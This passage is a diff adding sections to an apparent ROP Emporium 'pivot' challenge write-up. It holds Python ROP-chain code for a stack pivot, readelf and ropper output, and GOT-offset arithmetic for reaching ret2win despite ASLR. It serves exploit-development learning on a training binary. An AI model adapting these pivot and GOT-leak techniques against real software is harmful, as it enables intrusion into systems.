@@ -293,8 +293,151 @@ redirects execution to the big chain. That sounds like exactly enough for two
 64-bit gadget addresses plus one 64-bit operand assuming one of the gadgets
 contains a `pop`.
 
-### Phase One
+### Phase One - The Pivot
 
 We'll try this: (1) feed the first `read()` a placeholder of 256 bytes of "A"
 that presumably get stored at `0x7ffff77fef10`; (2) for the second `read()`,
 try pivoting to that address with the `pop rax` and `xchg rsp, rax` gadgets.
+
+These were my placeholder chain and pivot chain:
+
+```python
+def rop_chain():
+    """Build a ROP chain to exploit pivot."""
+    return b"A" * 256 # Temporary filler
+
+
+def pivot_chain():
+    """Build a small ROP chain to pivot to the big chain."""
+    offset = 40
+
+    leaked_addr = p64(0x7ffff77fef10)
+    pop_rax = p64(0x4009bb)
+    xchg_rsp_rax = p64(0x4009bd)
+
+    return b"X" * offset + pop_rax + leaked_addr + xchg_rsp_rax
+```
+
+I set a breakpoint on the `pop rax` instruction with `break *0x4009bb`,
+verified the "AAA..." placeholder in `gdb` with `x/16gx 0x7ffff77fef10`, and
+stepped through the pivot chain until it segfaulted at the `ret` instruction in
+the final gadget. I'm not confident that this is correct, but it seems to be.
+
+### Phase Two - Spelunking for `ret2win`
+
+With a potentially correct pivot in place, next comes the major functionality.
+
+The challenge description includes some very specific hints:
+
+> The ret2win() function in the libpivot shared object isn't imported, but that
+> doesn't mean you can't call it using ROP! You'll need to find the .got.plt
+> entry of foothold_function() and add the offset of ret2win() to it to resolve
+> its actual address. Notice that foothold_function() isn't called during normal
+> program flow, you'll have to call it first to update its .got.plt entry.
+
+My intentions were off the mark. Since `uselessFunction` calls `exit` after
+`foothold_function`, I was going to avoid calling it lest the program terminate
+before the ROP chain accomplishes its task. However, the hint makes it explicit
+that **we need to call `foothold_function`** to populate its `.got.plt` entry.
+
+### Offset to `ret2win`
+
+Running my old friend `objdump -M intel -d libpivot.so | less` and scrolling, I
+found that `foothold_function` is in the `.text` section of the shared object
+at 0x96a (2410) and `ret2win` is at 0xa81 (2689). Thus, if we can get the
+address of `foothold_function()` after it gets resolved and add 279 (2689 -
+2410), we'll defeat ASLR and know where `ret2win()` lives at runtime.
+
+There is a cool-looking gadget, `mov rax, qword ptr [rax]; ret;` at `0x4009c0`.
+Perhaps we can use that to fetch the resolved `.got.plt` entry for
+`foothold_function`. Previously I found the address of its PLT stub, but not
+knowing where to get the GOT offset, I asked Google how to "inspect the got/plt
+with binutils". It suggested `readelf -rW ./your_binary`.
+
+```sh
+$ readelf -rW pivot
+
+Relocation section '.rela.dyn' at offset 0x580 contains 3 entries:
+    Offset             Info             Type               Symbol's Value  Symbol's Name + Addend
+0000000000600ff0  0000000600000006 R_X86_64_GLOB_DAT      0000000000000000 __libc_start_main@GLIBC_2.2.5 + 0
+0000000000600ff8  0000000700000006 R_X86_64_GLOB_DAT      0000000000000000 __gmon_start__ + 0
+0000000000601070  0000000c00000005 R_X86_64_COPY          0000000000601070 stdout@GLIBC_2.2.5 + 0
+
+Relocation section '.rela.plt' at offset 0x5c8 contains 9 entries:
+    Offset             Info             Type               Symbol's Value  Symbol's Name + Addend
+0000000000601018  0000000100000007 R_X86_64_JUMP_SLOT     0000000000000000 free@GLIBC_2.2.5 + 0
+0000000000601020  0000000200000007 R_X86_64_JUMP_SLOT     0000000000000000 puts@GLIBC_2.2.5 + 0
+0000000000601028  0000000300000007 R_X86_64_JUMP_SLOT     0000000000000000 printf@GLIBC_2.2.5 + 0
+0000000000601030  0000000400000007 R_X86_64_JUMP_SLOT     0000000000000000 memset@GLIBC_2.2.5 + 0
+0000000000601038  0000000500000007 R_X86_64_JUMP_SLOT     0000000000000000 read@GLIBC_2.2.5 + 0
+0000000000601040  0000000800000007 R_X86_64_JUMP_SLOT     0000000000000000 foothold_function + 0
+0000000000601048  0000000900000007 R_X86_64_JUMP_SLOT     0000000000000000 malloc@GLIBC_2.2.5 + 0
+0000000000601050  0000000a00000007 R_X86_64_JUMP_SLOT     0000000000000000 setvbuf@GLIBC_2.2.5 + 0
+0000000000601058  0000000b00000007 R_X86_64_JUMP_SLOT     0000000000000000 exit@GLIBC_2.2.5 + 0
+```
+
+So, after symbol resolution, I think `0x601040` will contain the address of
+`foothold_function()` in the shared library. Do we also have gadgets to add 279
+to `rax` so we can reach `ret2win()`? Scrolling again through the output of
+`ropper -f pivot`, I see:
+
+```sh
+0x00000000004009c4: add rax, rbp; ret;
+```
+
+and
+
+```sh
+0x00000000004007c8: pop rbp; ret;
+```
+
+This should suffice, so I'll flesh out the ROP chain...
+
+The `TL/DR;` version looked like this:
+
+```python
+    return (
+        # Call foothold_function() via PLT so it gets resolved
+        pop_rax + foothold_plt + call_rax +
+        # Place .GOT.PLT address of foothold_function into RAX
+        pop_rax + foothold_got +
+        # Place offset to ret2win into RBX and add it to RAX
+        pop_rbp + offset_to_ret2win + add_rax_rbp +
+        # Call ret2win
+        call_rax
+    )
+```
+
+It segfaulted. Running it through a debugger, I saw that `foothold_function()`
+was called and its `.got.plt` entry was resolved. Then after the function call
+completed, instead of placing the updated address into `rax`, we went elsewhere
+(0x601040?) and crashed. I was puzzled to see `add rsp, 8` in `gdb` before the
+`ret` after `call rax`, so I took a fresh look at `ropper` output:
+
+```sh
+0x00000000004006b0: call rax;
+0x00000000004006b0: call rax; add rsp, 8; ret;
+```
+
+My eyes had completely missed that `call rax` was not a clean gadget followed
+immediately by a `ret`; it first added 8 to the stack pointer. This wouldn't
+matter if it were our final `call rax` because we would snatch the flag before
+the segfault. Here, however, we need for execution to continue unabated.
+
+Looking at `ropper` gadgets again, I couldn't find one to `sub rsp, 8` without
+adding back the 8 before returning. I tried a couple of fixes that -- while they
+didn't work -- had interesting results:
+
+1. Adding a `ret` between `call rax` and `pop rax` led to segfaulting in
+`register_tm_clones()`.
+
+2. Replacing that simple `ret` with `nop; leave; ret` *almost* fixed the ROP
+chain. We added 0x117 (279) *directly* to 0x601040, but we failed to
+dereference the address first with the `mov rax,QWORD PTR [rax]` gadget.
+
+Well, that's interesting. While tweaking portions of the writeup above, I
+realized that my ROP chain left out this gadget entirely:
+
+```python
+    mov_rax_ptr = p64(0x4009c0)     # mov rax,QWORD PTR [rax]
+```
